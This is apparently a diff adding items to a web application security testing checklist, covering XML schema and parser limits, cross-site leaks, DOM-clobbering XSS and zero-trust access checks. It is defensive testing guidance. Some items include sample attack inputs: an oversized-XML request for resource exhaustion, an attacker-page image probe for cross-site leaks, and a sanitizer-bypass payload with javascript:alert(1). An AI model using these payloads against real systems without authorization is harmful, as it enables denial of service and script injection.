+  *Expected:* The server ignores a schema or DTD in the document and does not fetch a remote schema. It validates against a local schema that only administrators can change.  
+  *Refs:* owasp_top10: A05:2025, A02:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; asvs: V1.5.1; cwe: CWE-611, CWE-829; other: OWASP DevGuide web app checklist: 02-frameworks-libraries.md
+
+- [ ] **WEB-XMLSEC-002** Test XML schema limits for data types, lengths and payload size  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review  
+  *Objective:* Find XML schemas that accept values with no length, range or type limits, which leads to errors and resource use.  
+  *Steps:*
+  1. Get the schema of the XML interface or the documented message format.
+  2. Look for elements typed as free strings where a number, a date or a fixed set is expected.
+  3. Send a very long value for each string and number element.
+  4. Send a large document and a document with many elements and attributes.
+  5. Measure the response time and the server memory.
+  *Example:* `python3 -c "print('<age>'+'9'*100000+'</age>')" > big.xml; curl -s -o /dev/null -w '%{time_total}\n' -H 'Content-Type: application/xml' --data-binary @big.xml https://target/api; compare the response time with a normal document`  
+  *Expected:* The schema sets type, length and range limits for each element. The server rejects an oversized document before it parses it fully.  
+  *Refs:* owasp_top10: A05:2025, A06:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; cwe: CWE-20, CWE-400; other: OWASP DevGuide web app checklist: 05-validate-inputs.md
+
+- [ ] **WEB-XMLSEC-003** Test XML parser handling of malformed documents and recovery mode  
+  *Severity if fail:* Medium | *Type:* Manual, Config Review | *Level:* ASVS L2  
+  *Objective:* Find XML parsers that repair or normalize invalid documents, so that two components read the same data in different ways.  
+  *Steps:*
+  1. Find out which XML parser and which options the application uses.
+  2. Send a document with a double hyphen in a comment and with a nested comment.
+  3. Send a document with an unclosed tag and look at the response.
+  4. Make sure the parser is not in recovery mode and rejects the document.
+  5. Compare the response time of a valid document and a malformed version of it.
+  *Example:* `curl -d '<a><!-- one <!-- two --></a>' -H "Content-Type: application/xml" https://target/xml; compare timing with curl -w "%{time_total}"`  
+  *Expected:* The server rejects malformed documents and does not repair them. A malformed document does not take more time than a valid one.  
+  *Refs:* owasp_top10: A05:2025; cheatsheet: XML_Security_Cheat_Sheet; wstg: WSTG-INJT-07; asvs: V1.5.3; cwe: CWE-20
+
+
+## XSLEAK
+
+- [ ] **WEB-XSLEAK-001** Test authenticated endpoints for cross-site leaks of user state  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Find endpoints whose behavior shows account state to an attacker page through error events, frame counts, focus or cache timing.  
+  *Steps:*
+  1. Pick endpoints that answer differently for logged-in users, admins or owners, such as status code, redirect or size.
+  2. Load each endpoint from a page on another origin as image, script, iframe or window.open, in a test environment.
+  3. Look for differences you can see: onload and onerror events, frame count, and load time.
+  4. Check that the endpoints send Cross-Origin-Resource-Policy, Cross-Origin-Opener-Policy and framing headers.
+  5. Make sure the server uses Sec-Fetch-Site or Sec-Fetch-Dest to reject cross-site requests to private resources.
+  6. Check that resources with user data use Cache-Control: no-store or an unpredictable URL.
+  *Example:* `Attacker page: <img src="https://target/api/user/1234" onload=... onerror=...>; curl -sI https://target/api/me -H "Sec-Fetch-Site: cross-site"`  
+  *Expected:* A cross-site page cannot tell the user state from the result of a request. Private resources need isolation headers and reject cross-site requests.  
+  *Refs:* owasp_top10: A01:2025; cheatsheet: XS_Leaks_Cheat_Sheet; wstg: WSTG-CLNT-09; cwe: CWE-203, CWE-200; capec: CAPEC-462
 
 
 ## XSS
@@ -6353,3 +6481,94 @@
   *Example:* `Example vulnerable pattern: const config = window.config || {}; without type checking or a namespaced container`  
   *Expected:* All globals are explicitly declared, strictly type-checked before use, and isolated in an application namespace.  
   *Refs:* asvs: V3.2.3; cheatsheet: DOM_Clobbering_Prevention_Cheat_Sheet; cwe: CWE-79
+
+- [ ] **WEB-XSS-016** Test DOM clobbering bypass of HTML sanitizers  
+  *Severity if fail:* High | *Type:* Manual, Code Review | *Level:* ASVS L2  
+  *Objective:* Find sinks that read window.NAME or document.getElementById(key) after a sanitizer that keeps id and name.  
+  *Steps:*
+  1. Read the code for globals that are read before assignment such as window.config.
+  2. Submit HTML that contains <a id=config><a id=config name=src href='payload'> through the sanitized field.
+  3. Reload the page and read the clobbered value from the DevTools console.
+  4. If a sanitizer runs, test the latest DOMPurify bypass for form or image with name attributes.
+  *Example:* `input: <form id=config><output id=config name=src>jav&Tab;ascript:alert(1)</output></form>`  
+  *Expected:* The sanitizer strips id and name on elements that can clobber globals, or the sink does not read named-element globals.  
+  *Refs:* cwe: CWE-79, CWE-1321; cheatsheet: Content_Security_Policy_Cheat_Sheet; other: https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/DOM%20Clobbering
+
+
+## ZTA
+
+- [ ] **WEB-ZTA-001** Test that access is granted per session and re-evaluated during the session  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Finds access that carries over between resources or stays valid after policy changes.  
+  *Steps:*
+  1. Log in and get access to resource A. Try to open resource B with the same session.
+  2. Make sure resource B needs its own authorization decision with least privileges.
+  3. Change a risk factor during an active session, such as device state or location.
+  4. Make sure the system asks for reauthentication or ends the session when policy requires it.
+  *Example:* `Two resources with different roles; change device posture or source IP in a test session`  
+  *Expected:* Each resource session gets its own authorization. A change in policy inputs triggers reauthentication or session end.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-863; nist_800_53: AC-3, AC-12
+
+- [ ] **WEB-ZTA-002** Test that the access policy uses risk signals beyond valid credentials  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Finds policies that grant access to anyone with a valid password or token.  
+  *Steps:*
+  1. Log in with valid credentials from an unmanaged device.
+  2. Log in with valid credentials from an unusual location and time.
+  3. Access a sensitive resource with a normal risk level, then with a high risk level.
+  4. Make sure the policy denies, limits or asks for stronger authentication as the risk rises.
+  5. Make sure the decision is logged with the signals used.
+  *Example:* `Conditional access test accounts; VPN or proxy for location change; second test device`  
+  *Expected:* High-risk access is denied or needs stronger authentication even with valid credentials. Each decision is logged.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-287; nist_800_53: AC-2, IA-2
+
+- [ ] **WEB-ZTA-003** Test device trust, health checks and revocation of access  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Finds unmanaged or compromised devices that keep access to resources.  
+  *Steps:*
+  1. Make sure all approved devices are registered with a certificate-based identity.
+  2. Connect from a device that is not registered. Make sure access is blocked or limited to an isolated session.
+  3. Make a test device fail a health check, such as an old OS patch level.
+  4. Make sure access is limited or removed automatically.
+  5. Mark a test device as compromised. Make sure its access ends at once.
+  *Example:* `MDM or EDR console; client certificate on a test device; test health policy`  
+  *Expected:* Only registered healthy devices get full access. Failed or compromised devices lose access automatically.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-287; nist_800_53: CM-8, AC-17
+
+- [ ] **WEB-ZTA-004** Check just-in-time administrator access and separate administrator accounts  
+  *Severity if fail:* High | *Type:* Config Review, Manual  
+  *Objective:* Finds permanent administrator rights that give an attacker standing access.  
+  *Steps:*
+  1. List accounts with administrator rights.
+  2. Make sure administrators use separate accounts for administration.
+  3. Make sure no account has always-on administrator rights.
+  4. Request elevated access on a test system. Make sure it is approved, time-limited and logged.
+  5. Make sure access ends automatically at expiry.
+  *Example:* `PAM tool export; role assignment list; test elevation request`  
+  *Expected:* No standing administrator rights exist. Elevated access is approved, expires on its own and is logged.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-250, CWE-269; nist_800_53: AC-6, AC-2
+
+- [ ] **WEB-ZTA-005** Test that an enforcement point cannot be bypassed to reach the resource  
+  *Severity if fail:* High | *Type:* Manual  
+  *Objective:* Finds resources that accept direct requests that skip the identity-aware proxy or gateway.  
+  *Steps:*
+  1. Find the identity-aware proxy, API gateway or ZTNA broker that protects the application.
+  2. Find the backend address of the application.
+  3. Send a request to the backend directly from a network the proxy does not control.
+  4. Send an API call with no identity through the gateway.
+  5. Make sure both requests are rejected.
+  *Example:* `curl -i https://BACKEND_HOST/ ; curl -i https://GATEWAY/api/resource`  
+  *Expected:* The backend accepts requests only from the enforcement point. Requests without valid identity are rejected.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-306, CWE-419; nist_800_53: AC-3, SC-7
+
+- [ ] **WEB-ZTA-006** Test automated response when an account or device shows signs of compromise  
+  *Severity if fail:* Medium | *Type:* Manual  
+  *Objective:* Finds environments that detect compromise but cannot isolate accounts or devices quickly.  
+  *Steps:*
+  1. Review the monitoring that feeds the policy engine, such as SIEM, behavior analysis and device health.
+  2. Trigger a harmless test alert for a test account, such as logins from two distant locations.
+  3. Make sure the account is isolated or must reauthenticate within the target time.
+  4. Make sure the team tracks detection and response times and policy violations.
+  *Example:* `SIEM test rule; incident record with MTTD and MTTR`  
+  *Expected:* A test alert isolates the account or device within the target time. The team tracks detection and response metrics.  
+  *Refs:* cheatsheet: Zero_Trust_Architecture_Cheat_Sheet; cwe: CWE-778; nist_800_53: SI-4, IR-4
